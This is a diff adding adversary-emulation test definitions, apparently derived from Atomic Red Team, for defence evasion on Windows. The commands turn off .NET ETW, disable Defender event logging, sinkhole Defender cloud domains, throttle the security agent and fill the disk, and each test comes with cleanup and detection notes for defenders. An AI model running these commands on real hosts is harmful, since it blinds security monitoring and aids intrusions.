+    cleanup:
+      shell: powershell
+      command: cmd /c "#{tool:psexec}" -accepteula -i -s cmd.exe /c logman update trace "#{session}" -p "#{provider}"
+        -ets
+      verify: if ((logman query "#{session}" -ets) -match [regex]::Escape("#{provider}")) { exit 0 } else { exit 1
+        }
+    analyst_notes:
+      triage: logman update trace ... --p commands; PsExec service creation (System 7045).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 1bacbbc5-9610-4339-b096-c6e066322a7f
+    name: .NET ETW turned off machine-wide (ETWEnabled, reg.exe)
+    description: Sets ETWEnabled to 0 under the .NET Framework key, so new .NET processes stop emitting ETW events
+      that EDRs use to see in-memory .NET assemblies.
+    source:
+      type: art
+      art_guid: 8a4c33be-a0d3-434a-bee6-315405edbd5b
+      art_name: Disable .NET Event Tracing for Windows Via Registry (cmd)
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); /f is added so reg.exe does not stop at an overwrite prompt when the value
+        exists; the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\Software\Microsoft\.NETFramework
+        value: ETWEnabled
+    execute:
+      shell: cmd
+      command: |
+        REG ADD HKLM\Software\Microsoft\.NETFramework /v ETWEnabled /t REG_DWORD /d 0 /f || exit /b 1
+    success_criteria: 'The registry write succeeds: ETWEnabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping.
+      false_positives: Performance tuning by administrators; rare.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 1e6bc87f-39ce-4676-ba86-8d9bc0a2e9e6
+    name: .NET ETW turned off machine-wide (ETWEnabled, PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: 19c07a45-452d-4620-90ed-4c34fffbe758
+      art_name: Disable .NET Event Tracing for Windows Via Registry (powershell)
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\Software\Microsoft\.NETFramework
+        value: ETWEnabled
+    execute:
+      shell: powershell
+      command: |
+        New-ItemProperty -Path HKLM:\Software\Microsoft\.NETFramework -Name ETWEnabled -Value 0 -PropertyType "DWord" -Force | Out-Null
+        if ((Get-ItemProperty HKLM:\Software\Microsoft\.NETFramework).ETWEnabled -ne 0) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: ETWEnabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping.
+      false_positives: Performance tuning by administrators; rare.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: ac226eb4-dc62-472a-ac42-9ac68a677ff7
+    name: Defender Operational event channel turned off (LockBit Black, reg.exe)
+    description: Sets Enabled to 0 for the Microsoft-Windows-Windows Defender/Operational channel, as LockBit Black
+      does, so Defender's detections stop being logged there.
+    source:
+      type: art
+      art_guid: f6df0b8e-2c83-44c7-ba5e-0fa4386bec41
+      art_name: LockBit Black - Disable the ETW Provider of Windows Defender -cmd
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKLM\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows Defender/Operational
+        value: Enabled
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows Defender/Operational" /v Enabled /t REG_DWORD /d 0 /f || exit /b 1
+    success_criteria: 'The registry write succeeds: Enabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping. Microsoft-Windows-Windows Defender/Operational events 5001 (real-time
+        protection off), 5007 (configuration changed) and 5010/5012; Defender tamper protection alerts.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 75581a5b-2e73-43bb-a6a8-bae984701a03
+    name: Defender Operational event channel turned off (LockBit Black, PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: 69fc085b-5444-4879-8002-b24c8e1a3e02
+      art_name: LockBit Black - Disable the ETW Provider of Windows Defender -Powershell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    registry:
+      - key: HKLM\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows Defender/Operational
+        value: Enabled
+    execute:
+      shell: powershell
+      command: |
+        New-ItemProperty "HKLM:\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows Defender/Operational" -Name Enabled -PropertyType DWord -Value 0 -Force | Out-Null
+        if ((Get-ItemProperty "HKLM:\Software\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-Windows Defender/Operational").Enabled -ne 0) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: Enabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes that turn ETW providers, autologger sessions or event channels off (Sysmon 13); telemetry
+        from the affected provider stopping.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 07f90c05-6261-4f91-a0fb-9a63848de07a
+    name: .NET ETW turned off for the user (COMPlus_ETWEnabled, reg.exe)
+    description: Sets the user environment variable COMPlus_ETWEnabled to 0, so .NET processes the user starts afterwards
+      do not emit ETW events.
+    source:
+      type: art
+      art_guid: fdac1f79-b833-4bab-b4a1-11b1ed676a4b
+      art_name: Disable .NET Event Tracing for Windows Via Environment Variable HKCU Registry - Cmd
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCU\Environment
+        value: COMPlus_ETWEnabled
+    execute:
+      shell: cmd
+      command: |
+        REG ADD HKCU\Environment /v COMPlus_ETWEnabled /t REG_SZ /d 0 /f || exit /b 1
+    success_criteria: 'The registry write succeeds: COMPlus_ETWEnabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes of COMPlus_ETWEnabled to HKCU\Environment or the machine environment (Sysmon 13).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: e9154c22-a11e-4545-b758-22d9c45cd7fb
+    name: .NET ETW turned off for the user (COMPlus_ETWEnabled, PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: b42c1f8c-399b-47ae-8fd8-763181395fee
+      art_name: Disable .NET Event Tracing for Windows Via Environment Variable HKCU Registry - PowerShell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCU\Environment
+        value: COMPlus_ETWEnabled
+    execute:
+      shell: powershell
+      command: |
+        New-ItemProperty -Path HKCU:\Environment -Name COMPlus_ETWEnabled -Value 0 -PropertyType "String" -Force | Out-Null
+        if ((Get-ItemProperty HKCU:\Environment).COMPlus_ETWEnabled -ne "0") { Write-Error "the value was not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: COMPlus_ETWEnabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes of COMPlus_ETWEnabled (Sysmon 13).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: b8dd71e8-98b4-4857-8b35-4bf027c1ee41
+    name: .NET ETW turned off machine-wide (COMPlus_ETWEnabled, reg.exe)
+    description: Sets the system environment variable COMPlus_ETWEnabled to 0, so .NET processes started afterwards
+      by any user do not emit ETW events.
+    source:
+      type: art
+      art_guid: 110b4281-43fe-405f-a184-5d8eaf228ebf
+      art_name: Disable .NET Event Tracing for Windows Via Environment Variable HKLM Registry - Cmd
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment
+        value: COMPlus_ETWEnabled
+    execute:
+      shell: cmd
+      command: |
+        REG ADD "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment" /v COMPlus_ETWEnabled /t REG_SZ /d 0 /f || exit /b 1
+    success_criteria: 'The registry write succeeds: COMPlus_ETWEnabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes of COMPlus_ETWEnabled to the machine environment (Sysmon 13).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 03604328-d76b-4e98-8583-b15bf377d384
+    name: .NET ETW turned off machine-wide (COMPlus_ETWEnabled, PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: 4d61779d-be7f-425c-b560-0cafb2522911
+      art_name: Disable .NET Event Tracing for Windows Via Environment Variable HKLM Registry - PowerShell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment
+        value: COMPlus_ETWEnabled
+    execute:
+      shell: powershell
+      command: |
+        New-ItemProperty -Path "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager\Environment" -Name COMPlus_ETWEnabled -Value 0 -PropertyType "String" -Force | Out-Null
+        if ((Get-ItemProperty "HKLM:\SYSTEM\CurrentControlSet\Control\Session Manager\Environment").COMPlus_ETWEnabled -ne "0") { Write-Error "the value was not written"; exit 1 }
+    success_criteria: 'The registry write succeeds: COMPlus_ETWEnabled is 0.'
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes of COMPlus_ETWEnabled (Sysmon 13).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 7b68be24-8dd0-42b9-a0d0-e0bbdb8829fa
+    name: Defender for Endpoint cloud names blocked through NRPT
+    description: Adds Name Resolution Policy Table rules that send Defender for Endpoint's cloud domains to 127.0.0.1,
+      so the sensor cannot reach its service while the host otherwise works normally.
+    source:
+      type: art
+      art_guid: 1174b5df-2c33-490f-8854-f5eb80c907ca
+      art_name: Block Cybersecurity communication by leveraging Windows Name Resolution Policy Table
+      changes: Rules are tagged with a SimTest comment and only those are removed in cleanup (ART removes rules by
+        a comment that could match rules made by others); success checks the rules exist; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        Add-DnsClientNrptRule -Namespace ".endpoint.security.microsoft.com" -NameServers 127.0.0.1 -Comment "SimTest T1685 NRPT block"
+        Add-DnsClientNrptRule -Namespace "endpoint.security.microsoft.com" -NameServers 127.0.0.1 -Comment "SimTest T1685 NRPT block"
+        Clear-DnsClientCache
+        if (@(Get-DnsClientNrptRule | Where-Object Comment -eq "SimTest T1685 NRPT block").Count -lt 2) { Write-Error "the rules were not added"; exit 1 }
+    success_criteria: Two NRPT rules for the Defender domains exist.
+    cleanup:
+      shell: powershell
+      command: |
+        Get-DnsClientNrptRule | Where-Object Comment -eq "SimTest T1685 NRPT block" | ForEach-Object { Remove-DnsClientNrptRule -Name $_.Name -Force }
+        Clear-DnsClientCache
+      verify: if (Get-DnsClientNrptRule | Where-Object Comment -eq "SimTest T1685 NRPT block") { exit 1 } else { exit
+        0 }
+    analyst_notes:
+      triage: NRPT changes (registry under Policies\Microsoft\Windows NT\DNSClient\DnsPolicyConfig or Dnscache\Parameters\DnsPolicyConfig);
+        the sensor going offline.
+      false_positives: DirectAccess and split-DNS configurations.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 9af2a809-644f-4f4f-9663-2b850bbb6f9d
+    name: Security agent traffic throttled with a QoS policy
+    description: Adds a QoS policy that limits a security agent's network traffic (MsSense.exe by default) to 8 bits
+      per second, so telemetry effectively stops reaching the cloud.
+    source:
+      type: art
+      art_guid: 7dd05b3e-0803-4852-9345-c494eb3e40fe
+      art_name: Throttle Cybersecurity Agent Network Traffic via QoS Policy
+      changes: The policy name starts with SimTest; success checks it exists; cleanup removes only that policy and
+        is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      process_name:
+        description: Agent executable to throttle.
+        type: string
+        default: MsSense.exe
+      throttle_rate:
+        description: Bits per second.
+        type: integer
+        default: 8
+      net_qos_policy_name:
+        description: Policy name.
+        type: string
+        default: SimTestAgentThrottling
+    dependencies:
+      - check: if (Get-Command New-NetQosPolicy -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The NetQos cmdlets are available
+    execute:
+      shell: powershell
+      command: |
+        New-NetQosPolicy -Name "#{net_qos_policy_name}" -AppPathNameMatchCondition "#{process_name}" -ThrottleRateActionBitsPerSecond #{throttle_rate} -PolicyStore ActiveStore | Out-Null
+        if (-not (Get-NetQosPolicy -PolicyStore ActiveStore | Where-Object Name -eq "#{net_qos_policy_name}")) { Write-Error "the policy was not created"; exit 1 }
+    success_criteria: The QoS policy exists in the active store.
+    cleanup:
+      shell: powershell
+      command: Get-NetQosPolicy -PolicyStore ActiveStore | Where-Object Name -eq "#{net_qos_policy_name}" | Remove-NetQosPolicy
+        -Confirm:$false
+      verify: if (Get-NetQosPolicy -PolicyStore ActiveStore | Where-Object Name -eq "#{net_qos_policy_name}") { exit
+        1 } else { exit 0 }
+    analyst_notes:
+      triage: New-NetQosPolicy targeting security agent executables (PowerShell 4104); agents reporting late or not
+        at all.
+      false_positives: Network teams shaping backup or update traffic.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: f38ce50a-b24c-48e6-a48b-11133170e82f
+    name: Large hidden file created with fsutil to exhaust disk space
+    description: Creates a hidden file of a chosen size (10 MB by default) in the user's TEMP folder with fsutil file
+      createnew, the technique ransomware uses with much larger sizes to fill the disk so Defender cannot update or
+      write logs.
+    source:
+      type: art
+      art_guid: 0486ee68-cfde-41a3-823f-7a0d96fa84a1
+      art_name: Impair Windows Defender via Disk Space Exhaustion using fsutil
+      changes: ART's marker-file bookkeeping is replaced by a fixed SimTest file name in TEMP; the path is still refused
+        outside TEMP; success checks the file has the requested size; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      file_path:
+        description: File to create (must be inside TEMP).
+        type: path
+        default: $env:TEMP\simtest-T1685-fill.bin
+      file_size_bytes:
+        description: Size in bytes.
+        type: integer
+        default: 10485760
+    execute:
+      shell: powershell
+      command: |
+        $targetPath = [System.IO.Path]::GetFullPath("#{file_path}")
+        $tempRoot = [System.IO.Path]::GetFullPath($env:TEMP).TrimEnd('\') + '\'
+        if (-not $targetPath.StartsWith($tempRoot, [System.StringComparison]::OrdinalIgnoreCase)) { Write-Error "refusing to create a file outside TEMP"; exit 1 }
+        fsutil.exe file createnew $targetPath #{file_size_bytes}
+        if ($LASTEXITCODE -ne 0) { Write-Error "fsutil failed"; exit 1 }
+        attrib +h $targetPath
+        if ((Get-Item -LiteralPath $targetPath -Force).Length -ne #{file_size_bytes}) { Write-Error "the file has the wrong size"; exit 1 }
+    success_criteria: The hidden file exists with the requested size.
+    cleanup:
+      shell: powershell
+      command: Remove-Item -LiteralPath ([System.IO.Path]::GetFullPath("#{file_path}")) -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path -LiteralPath ([System.IO.Path]::GetFullPath("#{file_path}"))) { exit 1 } else { exit 0
+        }
+    analyst_notes:
+      triage: fsutil file createnew with large sizes; low-disk-space events (System 2013).
+      false_positives: Developers creating test files.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
